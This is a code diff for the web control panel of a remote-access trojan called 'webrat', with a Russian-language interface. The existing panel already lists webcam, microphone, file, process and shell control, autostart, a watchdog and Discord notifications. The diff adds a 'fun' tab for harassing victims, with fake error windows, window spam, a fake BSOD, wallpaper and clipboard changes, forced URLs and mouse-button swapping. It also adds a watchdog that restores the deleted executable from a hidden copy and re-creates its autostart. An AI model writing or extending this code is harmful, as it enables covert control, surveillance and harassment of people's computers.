@@ -49,6 +49,13 @@ tbody tr.row{cursor:pointer}
 .about ul{margin:0 0 14px 16px;font:400 12.5px/1.9 Rubik,sans-serif;color:#a8a8a8}
 .about b{color:#e8e8e8;font-weight:500}
 .about .sign{margin-top:20px;font:500 10px Rubik,sans-serif;letter-spacing:.14em;text-transform:uppercase;color:#4a4a4a}
+.fun-grid{display:grid;gap:12px;grid-template-columns:repeat(auto-fill,minmax(310px,1fr));align-items:start}
+.fun-grid .card{padding:14px}
+.fun-2{display:flex;gap:8px}
+.fun-2>*{flex:1;min-width:0}
+.fun-grid textarea{width:100%;background:#0b0b0b;border:1px solid var(--line2);color:var(--fg);padding:8px;font:13px Rubik,sans-serif;resize:vertical;outline:none;border-radius:0}
+.fun-row{display:flex;gap:6px;align-items:center;margin-top:6px}
+.fun-row input{flex:1}
 `;
 
 const SNOW = `<script>
@@ -167,6 +174,7 @@ ${item('mic', 'микрофон', href + '?tab=mic')}
 ${item('fm', 'файлы', href + '?tab=fm')}
 ${item('proc', 'процессы', href + '?tab=proc')}
 ${item('sh', 'shell', href + '?tab=sh')}
+${item('fun', 'fun', href + '?tab=fun')}
 </nav><div class="side-foot">${esc(user.login)}<br>${esc(c.ip)}</div></aside>`;
 }
 
@@ -299,7 +307,9 @@ function aboutPage(user) {
     <li>файлы: просмотр, скачивание, папки архивом, загрузка, создание, удаление</li>
     <li>процессы с иконками и закрытием</li>
     <li>shell</li>
+    <li>fun: обои, ссылки, фейк-окна и спам, bsod, громкость, буфер, озвучка</li>
     <li>права администратора, автозапуск, планировщик, копирование себя, watchdog</li>
+    <li>самовосстановление автозапуска, задач и файла, если их снесли</li>
     <li>уведомления в дискорд: коннект, скриншот, system info</li>
     <li>disconnect и uninstall по правому клику в таблице</li>
   </ul>
@@ -350,7 +360,7 @@ function builderPage(user, tab) {
   <h3 style="margin-top:22px">watchdog</h3>
   <label class="sw"><input type="checkbox" id="wd"><span class="sw-i"></span><span class="sw-l">WatchDog</span></label>
   <label class="fld"><span>имя задачи WatchDog</span><input id="wdname" type="text" value="webrat_wd"></label>
-  <div class="out">раз в минуту проверяет процесс и поднимает его если закрыт. задача ставится в планировщик с этим именем</div>
+  <div class="out">раз в минуту проверяет файл и процесс: возвращает удалённый exe из скрытой копии, поднимает его и заново ставит автозапуск с задачами, если их снесли</div>
 </div>`;
 
   const discord = `<div class="card" style="max-width:520px">
@@ -714,7 +724,76 @@ function clientPage(user, c, tab) {
   const sh = `<div class="sh" id="out">готов</div>
 <div class="sh-in"><input id="cmd" placeholder="whoami"><button class="btn pri" id="run">выполнить</button></div>`;
 
-  const body = tab === 'fm' ? fm : tab === 'sh' ? sh : tab === 'cam' ? cam : tab === 'mic' ? mic : tab === 'proc' ? proc : rd;
+  const fun = `<div class="fun-grid">
+<div class="card">
+  <h3>обои</h3>
+  <label class="fld"><span>картинка (png / jpg)</span><input type="file" id="wfile" accept="image/png,image/jpeg"></label>
+  <button class="btn pri wide" id="wgo">поставить на рабочий стол</button>
+  <div class="out" id="wout">файл не выбран</div>
+</div>
+<div class="card">
+  <h3>открыть ссылку</h3>
+  <label class="fld"><span>адрес</span><input id="uurl" placeholder="https://…" spellcheck="false"></label>
+  <button class="btn wide" id="ugo">открыть в браузере</button>
+  <div class="out" id="uout">ждёт отправки</div>
+</div>
+<div class="card">
+  <h3>фейк ошибки</h3>
+  <label class="fld"><span>текст окна</span><textarea id="mtext" rows="3" placeholder="не удалось загрузить модуль ядра"></textarea></label>
+  <div class="fun-2">
+    <label class="fld"><span>кнопки</span><select id="mbtn"><option value="ok">ok</option><option value="okcancel">ok / cancel</option><option value="yesno">да / нет</option><option value="yesnocancel">да / нет / отмена</option><option value="retrycancel">повтор / отмена</option></select></label>
+    <label class="fld"><span>иконка</span><select id="mico"><option value="error">ошибка</option><option value="warn">внимание</option><option value="info">инфо</option><option value="question">вопрос</option></select></label>
+  </div>
+  <label class="fld"><span>заголовок</span><input id="mtitle" value="webrat"></label>
+  <button class="btn pri wide" id="mgo">показать</button>
+  <div class="out" id="mout">ждёт отправки</div>
+</div>
+<div class="card">
+  <h3>спам окнами</h3>
+  <label class="fld"><span>текст</span><textarea id="stext" rows="2" placeholder="критическая ошибка"></textarea></label>
+  <div class="fun-2">
+    <label class="fld"><span>сколько</span><input id="scount" type="number" value="30" min="1" max="200"></label>
+    <label class="fld"><span>пауза, мс</span><input id="sdelay" type="number" value="120" min="0" max="5000"></label>
+  </div>
+  <button class="btn pri wide" id="sgo">запустить спам</button>
+  <div class="out" id="sout">ждёт отправки</div>
+</div>
+<div class="card">
+  <h3>озвучка</h3>
+  <label class="fld"><span>текст</span><input id="vtext" placeholder="привет, я твой компьютер"></label>
+  <button class="btn wide" id="vgo">сказать голосом</button>
+  <div class="out" id="vout">ждёт отправки</div>
+</div>
+<div class="card">
+  <h3>синий экран</h3>
+  <div class="out">фейковый bsod на весь экран, закрывается кликом или любой клавишей</div>
+  <button class="btn pri wide" id="bgo">показать bsod</button>
+</div>
+<div class="card">
+  <h3>громкость</h3>
+  <label class="fld"><span>шагов</span><input id="lcount" type="number" value="5" min="1" max="60"></label>
+  <div class="fun-2">
+    <button class="btn" id="lup">громче</button>
+    <button class="btn" id="ldown">тише</button>
+  </div>
+  <button class="btn wide" id="lmute" style="margin-top:6px">mute</button>
+</div>
+<div class="card">
+  <h3>монитор и мышь</h3>
+  <button class="btn wide" id="ogoff">выключить монитор</button>
+  <button class="btn wide" id="oswap" style="margin-top:6px">поменять кнопки мыши</button>
+  <button class="btn wide" id="oicons" style="margin-top:6px">скрыть / показать иконки</button>
+  <div class="out" id="oout">ждёт отправки</div>
+</div>
+<div class="card">
+  <h3>буфер обмена</h3>
+  <label class="fld"><span>текст</span><textarea id="ctext" rows="2" placeholder="текст, который окажется в буфере"></textarea></label>
+  <button class="btn wide" id="cgo">скопировать</button>
+  <div class="out" id="cout">ждёт отправки</div>
+</div>
+</div>`;
+
+  const body = tab === 'fm' ? fm : tab === 'sh' ? sh : tab === 'fun' ? fun : tab === 'cam' ? cam : tab === 'mic' ? mic : tab === 'proc' ? proc : rd;
 
   return head(c.host, user.accent, user.snow !== false) + `<body><div class="app">${clientSidebar(user, c, tab)}<main>
 <header class="top">
@@ -1147,6 +1226,101 @@ async function run() {
 
 document.getElementById('run').onclick = run;
 shInput.addEventListener('keydown', (e) => { if (e.key === 'Enter') run(); });` : ''}
+${tab === 'fun' ? `
+const funOut = (id, s) => { const el = document.getElementById(id); if (el) el.textContent = s; };
+
+const wfile = document.getElementById('wfile');
+let wallData = '';
+wfile.onchange = () => {
+  const f = wfile.files[0];
+  if (!f) return;
+  const r = new FileReader();
+  r.onload = () => {
+    wallData = String(r.result).split(',')[1] || '';
+    funOut('wout', f.name + ' · ' + Math.round(f.size / 1024) + ' кб');
+  };
+  r.readAsDataURL(f);
+};
+document.getElementById('wgo').onclick = async () => {
+  if (!wallData) return funOut('wout', 'сначала выбери картинку');
+  funOut('wout', 'ставлю…');
+  const j = await cmd('wall', (wfile.files[0] || {}).name || 'wall', wallData);
+  funOut('wout', j.ok ? j.data : (j.data || 'не удалось'));
+};
+
+document.getElementById('ugo').onclick = async () => {
+  const u = document.getElementById('uurl').value.trim();
+  if (!u) return funOut('uout', 'нужна ссылка');
+  funOut('uout', 'открываю…');
+  const j = await cmd('url', u);
+  funOut('uout', j.ok ? j.data : (j.data || 'не удалось'));
+};
+
+function msgPayload(prefix) {
+  return JSON.stringify({
+    text: document.getElementById(prefix + 'text').value,
+    title: prefix === 'm' ? document.getElementById('mtitle').value : 'webrat',
+    buttons: prefix === 'm' ? document.getElementById('mbtn').value : 'ok',
+    icon: prefix === 'm' ? document.getElementById('mico').value : 'error'
+  });
+}
+
+document.getElementById('mgo').onclick = async () => {
+  if (!document.getElementById('mtext').value.trim()) return funOut('mout', 'нужен текст');
+  funOut('mout', 'показано, ждём нажатия…');
+  const j = await cmd('msg', msgPayload('m'));
+  funOut('mout', j.ok ? ('нажато: ' + j.data) : (j.data || 'не удалось'));
+};
+
+document.getElementById('sgo').onclick = async () => {
+  if (!document.getElementById('stext').value.trim()) return funOut('sout', 'нужен текст');
+  const count = document.getElementById('scount').value;
+  const delay = document.getElementById('sdelay').value;
+  funOut('sout', 'запускаю…');
+  const j = await cmd('spam', msgPayload('s'), delay + '|' + count);
+  funOut('sout', j.ok ? j.data : (j.data || 'не удалось'));
+};
+
+document.getElementById('vgo').onclick = async () => {
+  const t = document.getElementById('vtext').value.trim();
+  if (!t) return funOut('vout', 'нужен текст');
+  const j = await cmd('speak', t);
+  funOut('vout', j.ok ? j.data : (j.data || 'не удалось'));
+};
+
+document.getElementById('bgo').onclick = async () => {
+  const j = await cmd('bsod', '');
+  funOut('oout', j.ok ? j.data : (j.data || 'не удалось'));
+};
+
+const vol = async (dir) => {
+  const n = document.getElementById('lcount').value;
+  const j = await cmd('volume', dir, n);
+  funOut('oout', j.ok ? j.data : (j.data || 'не удалось'));
+};
+document.getElementById('lup').onclick = () => vol('up');
+document.getElementById('ldown').onclick = () => vol('down');
+document.getElementById('lmute').onclick = () => vol('mute');
+
+document.getElementById('ogoff').onclick = async () => {
+  const j = await cmd('monitor', '');
+  funOut('oout', j.ok ? j.data : (j.data || 'не удалось'));
+};
+document.getElementById('oswap').onclick = async () => {
+  const j = await cmd('swap', '');
+  funOut('oout', j.ok ? j.data : (j.data || 'не удалось'));
+};
+document.getElementById('oicons').onclick = async () => {
+  const j = await cmd('icons', '');
+  funOut('oout', j.ok ? j.data : (j.data || 'не удалось'));
+};
+
+document.getElementById('cgo').onclick = async () => {
+  const t = document.getElementById('ctext').value;
+  if (!t.trim()) return funOut('cout', 'нужен текст');
+  const j = await cmd('clip', t);
+  funOut('cout', j.ok ? j.data : (j.data || 'не удалось'));
+};` : ''}
 ${tab === 'fm' ? `
 const pathIn = document.getElementById('path');
 const list = document.getElementById('list');
